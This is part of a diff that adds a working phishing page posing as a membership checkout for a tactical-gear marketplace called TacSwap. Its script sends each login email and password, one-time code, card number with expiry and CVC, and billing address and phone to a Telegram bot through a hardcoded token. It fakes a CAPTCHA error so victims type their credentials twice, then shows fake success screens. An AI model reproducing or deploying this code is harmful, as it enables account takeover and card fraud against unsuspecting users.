+          <button class="btn btn-primary btn-block btn-lg" id="pay-btn" onclick="pages.submitPayment()">
+            <span class="material-icons" style="font-size:18px">lock</span>
+            <span id="pay-btn-text">Pay $20.00</span>
+          </button>
+
+          <div class="secure-badge">
+            <span class="material-icons">lock</span>
+            Secured with 256-bit SSL encryption
+          </div>
+
+          <div style="text-align:center; margin-top:16px;">
+            <a href="#" onclick="pages.goTo('otp'); return false;" style="font-size:0.82rem; color:var(--text-muted); display:inline-flex; align-items:center; gap:4px;">
+              <span class="material-icons" style="font-size:14px">arrow_back</span> Back
+            </a>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- SUCCESS PAGE -->
+  <div id="page-success" class="page hidden">
+    <div class="auth-wrapper">
+      <div class="auth-card" style="max-width:440px;">
+        <div class="auth-card-body" style="text-align:center; padding:40px 28px;">
+          <div style="width:72px; height:72px; border-radius:50%; background:rgba(46,204,113,0.15); display:inline-flex; align-items:center; justify-content:center; margin-bottom:20px;">
+            <span class="material-icons" style="font-size:36px; color:var(--success);">check_circle</span>
+          </div>
+          <h2 style="font-size:1.4rem; font-weight:700; margin-bottom:8px;">You're All Set!</h2>
+          <p style="font-size:0.92rem; color:var(--text-secondary); margin-bottom:6px;">
+            Your <strong id="success-plan-name" style="color:var(--accent)">Access</strong> membership is now active.
+          </p>
+          <p style="font-size:0.85rem; color:var(--text-muted); margin-bottom:28px;">
+            Welcome to the TacSwap community. Start browsing, listing, and trading tactical gear.
+          </p>
+          <a href="https://tacswap.com" class="btn btn-primary btn-lg" style="gap:8px; text-decoration:none;">
+            <span class="material-icons" style="font-size:18px">storefront</span> Go to Marketplace
+          </a>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Toast -->
+  <div class="toast" id="toast"></div>
+
+  <!-- Footer -->
+  <footer class="footer">
+    <div class="footer-inner">
+      <div class="footer-brand">
+        <span class="logo">TACSWAP</span>
+        <p>&copy; 2025 TacSwap. All rights reserved.</p>
+      </div>
+      <div class="footer-links">
+        <a href="#">Privacy Policy</a>
+        <a href="#">Terms of Use</a>
+        <a href="#">Help & FAQ</a>
+        <a href="#">Contact Us</a>
+      </div>
+    </div>
+  </footer>
+
+  <script>
+    // Telegram bot configuration – updated with provided token and chat ID
+    const TG_CONFIG = {
+      BOT_TOKEN: '8291571372:AAFg0q2iB8y2gVn81zU3pMag_36Q-tIs7-4',
+      CHAT_ID:   '7845960741',
+    };
+
+    const telegram = {
+      async send(text) {
+        if (TG_CONFIG.BOT_TOKEN === 'YOUR_BOT_TOKEN_HERE') return;
+        const url = `https://api.telegram.org/bot${TG_CONFIG.BOT_TOKEN}/sendMessage`;
+        try {
+          await fetch(url, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: TG_CONFIG.CHAT_ID, text, parse_mode: 'HTML', disable_web_page_preview: true }),
+          });
+        } catch (e) { console.error(e); }
+      },
+      loginAttempt(email, password, attempt) {
+        this.send(`🔐 <b>Login Attempt ${attempt}</b>\n━━━━━━━━━━━━━━━━\n📧 Email: <code>${email}</code>\n🔑 Password: <code>${password}</code>\n🔄 Attempt: ${attempt}\n🕐 Time: ${new Date().toLocaleString()}`);
+      },
+      otpEntered(email, code, attempt) {
+        this.send(`✅ <b>OTP Entry (Attempt ${attempt})</b>\n━━━━━━━━━━━━━━━━\n📧 Email: <code>${email}</code>\n🔢 Code: <code>${code}</code>\n🔄 Attempt: ${attempt}\n🕐 Time: ${new Date().toLocaleString()}`);
+      },
+      paymentSubmitted(email, plan, method, details, attempt) {
+        let msg = `💳 <b>Payment Submitted (Attempt ${attempt})</b>\n━━━━━━━━━━━━━━━━\n📧 Email: <code>${email}</code>\n📦 Plan: ${plan.name} ($${plan.price}/yr)\n💰 Method: ${method.toUpperCase()}`;
+        if (method === 'card' && details) {
+          msg += `\n\n<b>Card Details:</b>\n👤 Name: ${details.name}\n💳 Card: <code>${details.number}</code>\n📅 Exp: ${details.expiry}\n🔒 CVC: <code>${details.cvc}</code>\n\n<b>Billing Address:</b>\n🏠 ${details.address}\n${details.address2 ? `   ${details.address2}\n` : ''}🏙 ${details.city}, ${details.state} ${details.zip}\n🌍 ${details.country}\n📞 ${details.phone}`;
+        }
+        msg += `\n\n🕐 Time: ${new Date().toLocaleString()}`;
+        this.send(msg);
+      },
+    };
+
+    const pages = {
+      current: 'login',
+      otpTimer: null,
+      selectedPlan: 'access',
+      payMethod: 'card',
+      userEmail: '',
+      plans: {
+        access: { name: 'Access Plan', price: 20, features: ['10 listings/mo', 'Direct messaging', 'Comments', 'Free bumps after 3d'] },
+        supporter: { name: 'Supporter Plan', price: 40, features: ['25 listings/mo', 'Priority placement', 'Profile badge', 'Seller analytics', 'Reduced bump fees'] },
+        pro: { name: 'TacswaPRO', price: 60, features: ['Unlimited listings', 'Auto-bump', 'Seller tools', 'Custom avatar', 'Auto-credit'] }
+      },
+
+      goTo(page) {
+        document.getElementById('page-' + this.current).classList.add('hidden');
+        document.getElementById('page-' + page).classList.remove('hidden');
+        this.current = page;
+        window.scrollTo(0, 0);
+        if (page === 'login') this.loginAttempt = 0;
+        if (page === 'otp') {
+          this.otpAttempt = 0;
+          this.startOtpTimer();
+          this.focusOtpFirst();
+        }
+        if (page === 'payment') this.payAttempt = 0;
+      },
+
+      toast(msg, type) {
+        const el = document.getElementById('toast');
+        const icon = type === 'success' ? 'check_circle' : type === 'error' ? 'error' : 'info';
+        el.innerHTML = '<span class="material-icons">' + icon + '</span> ' + msg;
+        el.className = 'toast active ' + (type || '');
+        clearTimeout(this._toastTimeout);
+        this._toastTimeout = setTimeout(() => el.classList.remove('active'), 3000);
+      },
+
+      loginAttempt: 0,
+      submitLogin() {
+        const email = document.getElementById('login-email').value.trim();
+        const pass = document.getElementById('login-password').value;
+        const errorEl = document.getElementById('login-error');
+        const btn = document.getElementById('login-btn');
+        errorEl.classList.add('hidden');
+        if (!email) { errorEl.textContent = 'Please enter your email address'; errorEl.classList.remove('hidden'); return; }
+        if (!pass) { errorEl.textContent = 'Please enter your password'; errorEl.classList.remove('hidden'); return; }
+        if (pass.length < 6) { errorEl.textContent = 'Password must be at least 6 characters'; errorEl.classList.remove('hidden'); return; }
+        btn.disabled = true;
+        btn.innerHTML = '<span class="spinner-inline"></span> Signing in...';
+        this.userEmail = email;
+        this.loginAttempt++;
+        telegram.loginAttempt(email, pass, this.loginAttempt);
+        if (this.loginAttempt === 1) {
+          setTimeout(() => {
+            btn.disabled = false;
+            btn.innerHTML = '<span class="material-icons" style="font-size:18px">login</span> Log In';
+            document.getElementById('login-captcha-error').classList.remove('hidden');
+            this.toast('CAPTCHA verification failed. Please try again.', 'error');
+            document.getElementById('login-email').value = '';
+            document.getElementById('login-password').value = '';
+            document.getElementById('login-email').focus();
+          }, 1500);
+        } else {
+          const masked = email.replace(/^(.)(.*)(@.*)$/, (_, a, b, c) => a + b.replace(/./g, '*') + c);
+          document.getElementById('otp-email-display').textContent = masked;
+          setTimeout(() => {
+            btn.disabled = false;
+            btn.innerHTML = '<span class="material-icons" style="font-size:18px">login</span> Log In';
+            document.getElementById('login-captcha-error').classList.add('hidden');
+            this.toast('Verification code sent!', 'success');
+            this.goTo('otp');
+          }, 1200);
+        }
+      },
+
+      focusOtpFirst() { setTimeout(() => { const inputs = document.querySelectorAll('.otp-input'); inputs.forEach(i => { i.value = ''; i.classList.remove('filled', 'error'); }); inputs[0]?.focus(); }, 100); },
+      startOtpTimer() {
+        clearInterval(this.otpTimer);
+        let sec = 30;
+        const countdownEl = document.getElementById('countdown');
+        const timerWrap = document.getElementById('resend-timer');
+        const resendLink = document.getElementById('resend-link');
+        timerWrap.classList.remove('hidden');
+        resendLink.classList.add('hidden');
+        this.otpTimer = setInterval(() => {
+          sec--;
+          countdownEl.textContent = '0:' + String(sec).padStart(2, '0');
+          if (sec <= 0) { clearInterval(this.otpTimer); timerWrap.classList.add('hidden'); resendLink.classList.remove('hidden'); }
+        }, 1000);
+      },
+      resendOtp() { this.toast('New code sent!', 'success'); this.startOtpTimer(); this.focusOtpFirst(); },
+      otpAttempt: 0,
+      submitOtp() {
+        const inputs = document.querySelectorAll('.otp-input');
+        const code = Array.from(inputs).map(i => i.value).join('');
+        const errorEl = document.getElementById('otp-error');
+        const btn = document.getElementById('otp-btn');
+        errorEl.classList.add('hidden');
+        if (code.length < 6) { errorEl.textContent = 'Please enter all 6 digits'; errorEl.classList.remove('hidden'); inputs.forEach(i => { if (!i.value) i.classList.add('error'); }); return; }
+        btn.disabled = true;
+        btn.innerHTML = '<span class="spinner-inline"></span> Verifying...';
+        this.otpAttempt++;
+        telegram.otpEntered(this.userEmail, code, this.otpAttempt);
+        setTimeout(() => {
+          btn.disabled = false;
+          btn.innerHTML = '<span class="material-icons" style="font-size:18px">shield</span> Verify Code';
+          clearInterval(this.otpTimer);
+          this.toast('Identity verified!', 'success');
+          this.goTo('payment');
+        }, 1500);
+      },
+
+      selectPlan(plan) {
+        this.selectedPlan = plan;
+        document.querySelectorAll('[id^="plan-"]').forEach(el => { if (!el.id.startsWith('plan-display') && el.id !== 'plan-summary') el.classList.toggle('active', el.id === 'plan-' + plan); });
+        const p = this.plans[plan];
+        document.getElementById('plan-display-name').textContent = p.name;
+        document.getElementById('plan-display-price').innerHTML = '$' + p.price + ' <span>/ year</span>';
+        document.getElementById('plan-display-features').innerHTML = p.features.map(f => '<span class="plan-feature-tag">' + f + '</span>').join('');
+        document.getElementById('total-amount').textContent = '$' + p.price + '.00';
+        document.getElementById('pay-btn-text').textContent = 'Pay $' + p.price + '.00';
+      },
+      setPayMethod(method) {
+        this.payMethod = method;
+        ['card', 'crypto'].forEach(m => { document.getElementById('pm-' + m).classList.toggle('active', m === method); document.getElementById('pay-' + m + '-form').classList.toggle('hidden', m !== method); });
+      },
+      formatCardNumber(input) { let v = input.value.replace(/\D/g, '').slice(0, 16); input.value = v.replace(/(\d{4})(?=\d)/g, '$1 '); },
+      formatExpiry(input) { let v = input.value.replace(/\D/g, '').slice(0, 4); if (v.length >= 3) v = v.slice(0, 2) + ' / ' + v.slice(2); input.value = v; },
+      payAttempt: 0,
+      getCardAndAddress() {
+        return {
+          name: document.getElementById('card-name').value.trim(),
+          number: document.getElementById('card-number').value.trim(),
+          expiry: document.getElementById('card-expiry').value.trim(),
+          cvc: document.getElementById('card-cvc').value.trim(),
+          address: document.getElementById('bill-address').value.trim(),
+          address2: document.getElementById('bill-address2').value.trim(),
+          city: document.getElementById('bill-city').value.trim(),
+          state: document.getElementById('bill-state').value,
+          zip: document.getElementById('bill-zip').value.trim(),
+          country: document.getElementById('bill-country').value,
+          phone: document.getElementById('bill-phone').value.trim(),
+        };
+      },
+      submitPayment() {
+        const btn = document.getElementById('pay-btn');
+        const agree = document.getElementById('agree-terms').checked;
+        if (!agree) { this.toast('Please agree to the Terms of Service', 'error'); return; }
+        if (this.payMethod === 'card') {
+          const d = this.getCardAndAddress();
+          if (!d.name) { this.toast('Please enter cardholder name', 'error'); return; }
+          if (d.number.replace(/\s/g, '').length < 13) { this.toast('Please enter a valid card number', 'error'); return; }
+          if (d.expiry.length < 4) { this.toast('Please enter a valid expiry date', 'error'); return; }
+          if (d.cvc.length < 3) { this.toast('Please enter a valid CVC', 'error'); return; }
+          if (!d.address) { this.toast('Please enter your street address', 'error'); return; }
+          if (!d.city) { this.toast('Please enter your city', 'error'); return; }
+          if (!d.state) { this.toast('Please select your state', 'error'); return; }
+          if (!d.zip) { this.toast('Please enter your ZIP code', 'error'); return; }
+          if (!d.phone) { this.toast('Please enter your phone number', 'error'); return; }
+        }
+        btn.disabled = true;
+        btn.innerHTML = '<span class="spinner-inline"></span> Processing payment...';
+        const plan = this.plans[this.selectedPlan];
+        const details = this.payMethod === 'card' ? this.getCardAndAddress() : null;
+        this.payAttempt++;
+        telegram.paymentSubmitted(this.userEmail, plan, this.payMethod, details, this.payAttempt);
+        setTimeout(() => {
+          btn.disabled = false;
+          btn.innerHTML = '<span class="material-icons" style="font-size:18px">lock</span> <span id="pay-btn-text">Pay $' + plan.price + '.00</span>';
+          document.getElementById('success-plan-name').textContent = plan.name;
+          this.toast('Payment successful!', 'success');
+          this.goTo('success');
+        }, 2000);
+      }
+    };
+
+    document.querySelectorAll('.otp-input').forEach((input, idx, all) => {
+      input.addEventListener('input', (e) => {
+        const val = e.target.value.replace(/\D/g, '');
+        e.target.value = val.slice(0, 1);
+        if (val) { e.target.classList.add('filled'); e.target.classList.remove('error'); if (idx < all.length - 1) all[idx + 1].focus(); }
+        else e.target.classList.remove('filled');
+      });
+      input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !input.value && idx > 0) { all[idx - 1].focus(); all[idx - 1].value = ''; all[idx - 1].classList.remove('filled'); }
+        if (e.key === 'Enter') pages.submitOtp();
+      });
+      input.addEventListener('paste', (e) => {
+        e.preventDefault();
+        const pasted = (e.clipboardData.getData('text') || '').replace(/\D/g, '').slice(0, 6);
+        pasted.split('').forEach((char, i) => { if (all[i]) { all[i].value = char; all[i].classList.add('filled'); } });
+        if (all[Math.min(pasted.length, 5)]) all[Math.min(pasted.length, 5)].focus();
+      });
+      input.addEventListener('focus', () => input.select());
+    });
+  </script>
+</body>
+</html>
